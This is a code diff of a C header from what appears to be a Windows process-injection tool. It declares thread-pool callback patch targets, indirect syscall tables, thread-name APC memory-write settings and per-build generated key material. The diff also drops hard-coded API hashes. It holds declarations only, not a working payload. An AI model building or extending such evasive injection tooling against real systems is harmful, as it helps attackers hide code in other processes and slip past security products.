@@ -7,10 +7,11 @@
 #define HEADERS_H
 
 
-#include <Windows.h>
-#include <Strsafe.h>
+#include <windows.h>
 #include <intrin.h>
 #include <immintrin.h>
+#include <string.h>
+#include <wchar.h>
 
 #include "Structures.h"
 #include "DbgMacros.h"               
@@ -18,18 +19,24 @@
 #include "IndirectSyscalling.h"     
 #include "ResolveAPIs.h"       
 #include "ReadThroughGadgets.h"
+#include "WlCrypto.h"
+#include "WlRules.h"
+#include "Generated.h"       // per-build hashes, key material, rules and switches (written by whispergen.py)
 
-#pragma comment(lib, "Shlwapi.lib")
-#pragma comment(lib, "User32.lib") 
+// MSVC and mingw spell alignment differently
+#if defined(_MSC_VER)
+#define WL_ALIGN(n)                   __declspec(align(n))
+#else
+#define WL_ALIGN(n)                   __attribute__((aligned(n)))
+#endif
 
 // =================================================================================================================
 // The following constants are used only in WriteMemoryViaThreadNameApc
 // Read the comments in WriteMemoryViaThreadNameApc for more info
 
 #define MAX_THREAD_NAME_LEN         0xFFFE                                          // Kernel cap for ThreadNameInformation: 64KB - sizeof(WCHAR)
-// #define TNC_WAIT_TIMEOUT_MS         5000                                         // 5-second ceiling per chunk 
-
-#define TNC_WAIT_TIMEOUT_MS         60000000                                        // DBG
+// TNC_WAIT_TIMEOUT_MS (--timeout) and SPAWN_HARDENED_CHILDREN (--no-harden) are baked by whispergen.py into Generated.h
+#define WL_CHUNK_MIN                1024                                            // Smallest TNC chunk when WL_CHUNK_RANDOM is on
 
 
 /* OPTION 1 */
@@ -57,55 +64,6 @@ C_ASSERT(sizeof(((PEB*)0)->SpareUlongs) >= sizeof(PVOID));                      
 
 // =================================================================================================================
 
-/*
-python.exe .\Crc32bHasher.py NtQuerySystemInformation NtOpenProcess NtQueryInformationProcess NtClose NtOpenThread NtQueryVirtualMemory NtAllocateVirtualMemory RtlFillMemory RtlMoveMemory NtQueueApcThread
-NtProtectVirtualMemory NtCreateUserProcess RtlCreateProcessParametersEx RtlDestroyProcessParameters RtlInitUnicodeString NtAlertThread NtSetInformationThread NtReadVirtualMemory GetThreadDescription NtCreateEvent
-NtDuplicateObject NtWaitForSingleObject NtSetEvent NtQueryInformationThread NtSetIoCompletion NtQueryInformationWorkerFactory NtCreateNamedPipeFile NtCreateJobObject NtAlpcCreatePort
-TpAllocIoCompletion TpAllocAlpcCompletion TpAllocJobNotification TpReleaseIoCompletion TpReleaseAlpcCompletion TpReleaseJobNotification
-*/
-#define CRC32B_NTQUERYSYSTEMINFORMATION                 0x97FD2398
-#define CRC32B_NTOPENPROCESS                            0xDBF381B5
-#define CRC32B_NTQUERYINFORMATIONPROCESS                0xA5C44C50
-#define CRC32B_NTCLOSE                                  0x0D09C750
-#define CRC32B_NTOPENTHREAD                             0xB7A26D79
-#define CRC32B_NTQUERYVIRTUALMEMORY                     0x03F6F38C
-#define CRC32B_NTALLOCATEVIRTUALMEMORY                  0xE0762FEB
-#define CRC32B_RTLFILLMEMORY                            0xEF153911
-#define CRC32B_RTLMOVEMEMORY                            0x1C0CD35C
-#define CRC32B_NTQUEUEAPCTHREAD                         0x235B0390
-#define CRC32B_NTPROTECTVIRTUALMEMORY                   0x5C2D1A97
-#define CRC32B_NTCREATEUSERPROCESS                      0x05AAA327
-#define CRC32B_RTLCREATEPROCESSPARAMETERSEX             0x336B43C3
-#define CRC32B_RTLDESTROYPROCESSPARAMETERS              0x725AA62D
-#define CRC32B_RTLINITUNICODESTRING                     0x7AA7B69B
-#define CRC32B_NTALERTTHREAD                            0xD4A60DEB
-#define CRC32B_NTSETINFORMATIONTHREAD                   0x466F2056
-#define CRC32B_NTREADVIRTUALMEMORY                      0x81223212
-#define CRC32B_GETTHREADDESCRIPTION                     0xE188A086
-#define CRC32B_NTCREATEEVENT                            0xA4A397F8
-#define CRC32B_NTDUPLICATEOBJECT                        0xD23B7C02
-#define CRC32B_NTWAITFORSINGLEOBJECT                    0xDD554681
-#define CRC32B_NTSETEVENT                               0x606FC7B2
-#define CRC32B_NTQUERYINFORMATIONTHREAD                 0x31133574
-#define CRC32B_NTSETIOCOMPLETION                        0xC9EA591B
-#define CRC32B_NTQUERYINFORMATIONWORKERFACTORY          0x276FEB87
-#define CRC32B_NTCREATENAMEDPIPEFILE                    0x1457681F
-#define CRC32B_NTCREATEJOBOBJECT                        0x97DE3BF9
-#define CRC32B_NTALPCCREATEPORT                         0xD670D45E
-#define CRC32B_TPALLOCIOCOMPLETION                      0x749DA510
-#define CRC32B_TPALLOCALPCCOMPLETION                    0x7175BA70
-#define CRC32B_TPALLOCJOBNOTIFICATION                   0xFF58F5A0
-#define CRC32B_TPRELEASEIOCOMPLETION                    0x2BE00020
-#define CRC32B_TPRELEASEALPCCOMPLETION                  0x088F8499
-#define CRC32B_TPRELEASEJOBNOTIFICATION                 0x26F75542
-/*
-python.exe .\Crc32bHasher.py -i ntdll.dll kernel32.dll
-*/
-#define CRC32B_NTDLLDLL                                 0x84C05E40
-#define CRC32B_KERNEL32DLL                              0x6AE69F02
-
-// =================================================================================================================
-
 // Safety cap for the PoolObjectList walk.
 #define POOL_OBJECT_LIST_MAX_ITER                   512
 
@@ -130,6 +88,17 @@ python.exe .\Crc32bHasher.py -i ntdll.dll kernel32.dll
      (UINT64)PROCESS_CREATION_MITIGATION_POLICY_IMAGE_LOAD_NO_LOW_LABEL_ALWAYS_ON       |                             \
      (UINT64)PROCESS_CREATION_MITIGATION_POLICY_EXTENSION_POINT_DISABLE_ALWAYS_ON)
 
+// Mitigation policy applied to the Writer/Flipper children. The rundll32.exe children of a DLL build have to
+// load the (unsigned) DLL, so BLOCK_NON_MICROSOFT_BINARIES is dropped for them.
+#if WL_IS_DLL
+#define WL_CHILD_MITIGATION                                                                                           \
+    ((UINT64)PROCESS_CREATION_MITIGATION_POLICY_IMAGE_LOAD_NO_REMOTE_ALWAYS_ON          |                             \
+     (UINT64)PROCESS_CREATION_MITIGATION_POLICY_IMAGE_LOAD_NO_LOW_LABEL_ALWAYS_ON       |                             \
+     (UINT64)PROCESS_CREATION_MITIGATION_POLICY_EXTENSION_POINT_DISABLE_ALWAYS_ON)
+#else
+#define WL_CHILD_MITIGATION                            MITIGATION_POLICY_HARDENED
+#endif
+
 
 typedef NTSTATUS (NTAPI *fnRtlCreateProcessParametersEx)(
     OUT PRTL_USER_PROCESS_PARAMETERS   *pProcessParameters,
@@ -147,11 +116,6 @@ typedef NTSTATUS (NTAPI *fnRtlCreateProcessParametersEx)(
 
 typedef NTSTATUS (NTAPI *fnRtlDestroyProcessParameters)(
     IN PRTL_USER_PROCESS_PARAMETERS     pProcessParameters
-);
-
-typedef VOID (NTAPI *fnRtlInitUnicodeString)(
-    OUT PUNICODE_STRING                 DestinationString,
-    IN  PCWSTR                          SourceString OPTIONAL
 );
 
 // =================================================================================================================
@@ -222,9 +186,9 @@ typedef struct _API_IMPORTS
     // ntdll - Rtl helpers
     PVOID                              pRtlFillMemory;
     PVOID                              pRtlMoveMemory;
+    PVOID                              pRtlFreeHeap;
     fnRtlCreateProcessParametersEx     pRtlCreateProcessParametersEx;
     fnRtlDestroyProcessParameters      pRtlDestroyProcessParameters;
-    fnRtlInitUnicodeString             pRtlInitUnicodeString;
 
     // ntdll - Nt (Called Via APCs) 
     PVOID                              pNtSetEvent;
@@ -254,6 +218,7 @@ typedef struct _NT_SYSCALLS
     NT_SYSCALL  ntClose;
     NT_SYSCALL  ntQueryVirtualMemory;
     NT_SYSCALL  ntAllocateVirtualMemory;
+    NT_SYSCALL  ntFreeVirtualMemory;
     NT_SYSCALL  ntQueueApcThread;
     NT_SYSCALL  ntProtectVirtualMemory;
     NT_SYSCALL  ntCreateUserProcess;
@@ -266,6 +231,16 @@ typedef struct _NT_SYSCALLS
     NT_SYSCALL  ntSetIoCompletion;
     NT_SYSCALL  ntQueryInformationWorkerFactory;
     NT_SYSCALL  ntQueryInformationThread;
+    NT_SYSCALL  ntDelayExecution;
+    NT_SYSCALL  ntGetContextThread;
+    NT_SYSCALL  ntOpenFile;
+    NT_SYSCALL  ntQueryVolumeInformationFile;
+    NT_SYSCALL  ntOpenSymbolicLinkObject;
+    NT_SYSCALL  ntQuerySymbolicLinkObject;
+    NT_SYSCALL  ntCreateIoCompletion;
+    NT_SYSCALL  ntCreateWorkerFactory;
+    NT_SYSCALL  ntOpenProcessToken;
+    NT_SYSCALL  ntQueryInformationToken;
 
     NT_SYSCALL  ntCreateNamedPipeFile;
     NT_SYSCALL  ntCreateJobObject;
@@ -291,12 +266,8 @@ typedef struct _TP_INJECT_TARGET
     PVOID           pTpDirectCallbackVA;     // VA of &TP_DIRECT.Callback (8-byte patch target)
     PVOID           pOriginalCallback;       // Current Callback value   (seeded into restore stub)
 
-    // RWX Reuse State 
-    BOOL            bReusedRwx;              // If TRUE (we found reusable RWX region), injection logic skips NtAllocateVirtualMemory & NtProtectVirtualMemory
-    PVOID           pReusedRwxBase;          // Base of reused region (NULL if bReusedRwx == FALSE)
-    SIZE_T          cbReusedRwxSize;         // Size of reused region (0    if bReusedRwx == FALSE)
-
 } TP_INJECT_TARGET, *PTP_INJECT_TARGET;
+
 
 
 // =================================================================================================================
